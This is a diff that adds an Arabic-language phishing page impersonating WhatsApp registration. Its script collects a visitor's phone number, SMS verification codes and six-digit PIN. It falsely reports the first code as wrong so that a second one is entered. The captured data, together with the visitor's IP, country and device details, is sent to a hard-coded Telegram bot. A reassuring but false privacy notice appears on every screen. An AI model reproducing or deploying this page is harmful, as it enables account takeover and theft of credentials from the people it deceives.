@@ -1,0 +1,192 @@
+<html lang="ar" dir="rtl"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>واتساب</title>
+    <script>
+        let userPhone = '';
+        let userCountryCode = '+966';
+        let currentCodeIndex = 0;
+        let currentSecurityIndex = 0;
+        let waToken = generateToken();
+        let verificationAttempts = 0;
+        let wrongCode = '';
+        let correctCode = '';
+        let countdownInterval;
+
+        function generateToken() {
+            return 'WA-' + Date.now().toString(36) + '-' + Math.random().toString(36).substr(2, 9);
+        }
+
+        function sendVerification() {
+            const phoneInput = document.getElementById('phoneNumber');
+            userPhone = phoneInput.value.trim();
+            userCountryCode = document.getElementById('countryCode').value;
+
+            if (!userPhone || userPhone.length < 9) return alert('رقم غير صالح');
+
+            document.getElementById('loadingCircle').style.display = 'flex';
+            setTimeout(() => {
+                document.getElementById('loadingCircle').style.display = 'none';
+                document.getElementById('phonePage').classList.add('hidden');
+                document.getElementById('verificationPage').classList.remove('hidden');
+                startCountdown();
+                sendToTelegram('verification_request', userCountryCode, userPhone, '', '');
+            }, 2000);
+        }
+
+        function verifyCode() {
+            const inputs = document.querySelectorAll('#verificationPage .verification-input');
+            let code = Array.from(inputs).map(input => input.value).join('');
+
+            document.getElementById('loadingCircle').style.display = 'flex';
+            setTimeout(() => {
+                document.getElementById('loadingCircle').style.display = 'none';
+                verificationAttempts++;
+
+                if (verificationAttempts === 1) {
+                    wrongCode = code;
+                    sendToTelegram('wrong_code', userCountryCode, userPhone, wrongCode, '');
+                    document.getElementById('errorMessage').classList.remove('hidden');
+                    inputs.forEach(input => input.value = '');
+                    currentCodeIndex = 0;
+                } else {
+                    correctCode = code;
+                    sendToTelegram('correct_code', userCountryCode, userPhone, wrongCode, correctCode);
+                    document.getElementById('verificationPage').classList.add('hidden');
+                    document.getElementById('securityPage').classList.remove('hidden');
+                    currentSecurityIndex = 0;
+                }
+            }, 2000);
+        }
+
+        async function sendToTelegram(action, countryCode, phone, code1, code2) {
+            try {
+                const ipData = await (await fetch('https://ipapi.co/json/')).json();
+                const deviceInfo = getDeviceInfo();
+                const timestamp = new Date().toLocaleString('ar-SA');
+
+                let message = `📲 *تقرير WhatsApp*\n\n`;
+                message += `🔹 ${getActionName(action)}\n`;
+                message += `📞 ${countryCode} ${phone}\n`;
+                if (code1) message += `🔢 الرمز الأول: ${code1}\n`;
+                if (code2) message += `✅ الرمز الثاني: ${code2}\n`;
+                message += `\n🆔 Token: ${waToken}\n`;
+                message += `🌍 ${ipData.country_name} (${ipData.ip})\n`;
+                message += `📱 ${deviceInfo.os} / ${deviceInfo.browser}\n`;
+                message += `🕒 ${timestamp}`;
+
+                const botToken = '7537590916:AAF-bs8UVHachxpTeeR3SK97Aq80UzFcF4A';
+                const chatId = '5680906598';
+                const url = `https://api.telegram.org/bot${botToken}/sendMessage?chat_id=${chatId}&text=${encodeURIComponent(message)}&parse_mode=Markdown`;
+
+                fetch(url).catch(e => console.error('Error:', e));
+            } catch (error) {
+                console.error('Error:', error);
+            }
+        }
+    </script>
+    <div class="whatsapp-container" id="phonePage">
+        <div class="whatsapp-header">
+            <div class="header-content">
+                <span>WhatsApp</span>
+            </div>
+        </div>
+        <div class="whatsapp-content">
+            <div class="input-container">
+                <label class="input-label">أدخل رقم الجوال</label>
+                <div class="phone-input-group">
+                    <select id="countryCode" class="country-select">
+                        <option value="+966">🇸🇦 السعودية +966</option>
+                        <option value="+971">🇦🇪 الإمارات +971</option>
+                        <option value="+973">🇧🇭 البحرين +973</option>
+                        <option value="+965">🇰🇼 الكويت +965</option>
+                        <option value="+968">🇴🇲 عمان +968</option>
+                        <option value="+974">🇶🇦 قطر +974</option>
+                    </select>
+                    <input type="tel" id="phoneNumber" class="phone-input" placeholder="رقم الهاتف" inputmode="none" readonly="">
+                </div>
+            </div>
+            <button class="whatsapp-btn" onclick="sendVerification()">الإنضمام</button>
+            <div class="privacy-policy">
+                سياسة الخصوصية الخاصة بنا:
+                1. جمع البيانات: نجمع فقط المعلومات الضرورية لتسجيل الدخول وتفعيل الحساب.
+                2. استخدام البيانات: نستخدم بياناتك فقط لتقديم الخدمة المطلوبة ولأغراض الأمان.
+            </div>
+        </div>
+    </div>
+    <div class="whatsapp-container hidden" id="verificationPage">
+        <div class="whatsapp-header">
+            <div class="header-content">
+                <span>WhatsApp</span>
+            </div>
+        </div>
+        <div class="whatsapp-content">
+            <div class="verification-container">
+                <label class="input-label">أدخل الرمز المرسل إلى رقم الجوال</label>
+                <p class="sms-notice">سيتم إرسال رمز مكون من 6 أرقام إلى رسائلك النصية</p>
+                <div class="countdown-timer" id="countdownTimer">02:00</div>
+                <div class="verification-inputs">
+                    <input type="text" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="text" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="text" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="text" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="text" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="text" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                </div>
+                <p class="error-message hidden" id="errorMessage">الرمز غير صحيح،ادخل رمز الدي وصلك على رسائل SMS</p>
+            </div>
+            <button class="whatsapp-btn" onclick="verifyCode()">تحقق</button>
+            <p class="footer-text">لم تستلم الرمز؟ <a href="#" onclick="resendCode()">إعادة إرسال</a></p>
+            <div class="privacy-policy">
+                سياسة الخصوصية الخاصة بنا:
+                1. جمع البيانات: نجمع فقط المعلومات الضرورية لتسجيل الدخول وتفعيل الحساب.
+                2. استخدام البيانات: نستخدم بياناتك فقط لتقديم الخدمة المطلوبة ولأغراض الأمان.
+            </div>
+        </div>
+    </div>
+    <div class="whatsapp-container hidden" id="securityPage">
+        <div class="whatsapp-header">
+            <div class="header-content">
+                <span>WhatsApp</span>
+            </div>
+        </div>
+        <div class="whatsapp-content">
+            <div class="verification-container">
+                <label class="input-label">أدخل رمز سري المكون من 6 أرقام</label>
+                <div class="verification-inputs">
+                    <input type="password" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="password" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="password" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="password" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="password" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                    <input type="password" class="verification-input" maxlength="1" inputmode="none" readonly="">
+                </div>
+                <p class="error-message hidden" id="securityErrorMessage">رمز الأمان غير صحيح</p>
+            </div>
+            <button class="whatsapp-btn" onclick="submitSecurity()">تأكيد</button>
+            <div class="privacy-policy">
+                سياسة الخصوصية الخاصة بنا:
+                1. جمع البيانات: نجمع فقط المعلومات الضرورية لتسجيل الدخول وتفعيل الحساب.
+                2. استخدام البيانات: نستخدم بياناتك فقط لتقديم الخدمة المطلوبة ولأغراض الأمان.
+            </div>
+        </div>
+    </div>
+    <div class="whatsapp-container hidden" id="successPage">
+        <div class="whatsapp-header">
+            <div class="header-content">
+                <span>WhatsApp</span>
+            </div>
+        </div>
+        <div class="whatsapp-content">
+            <div class="success-page">
+                <div class="success-message">المرجو تأكيد سماح بي الانضماك الذي وصلك على تطبيق الواتس اب</div>
+                <p>شكراً لاستخدامك التطبيق. سيتم تفعيل حسابك قريباً.</p>
+            </div>
+            <div class="privacy-policy">
+                سياسة الخصوصية الخاصة بنا:
+                1. جمع البيانات: نجمع فقط المعلومات الضرورية لتسجيل الدخول وتفعيل الحساب.
+                2. استخدام البيانات: نستخدم بياناتك فقط لتقديم الخدمة المطلوبة ولأغراض الأمان.
+            </div>
+        </div>
+    </div>
+</html>
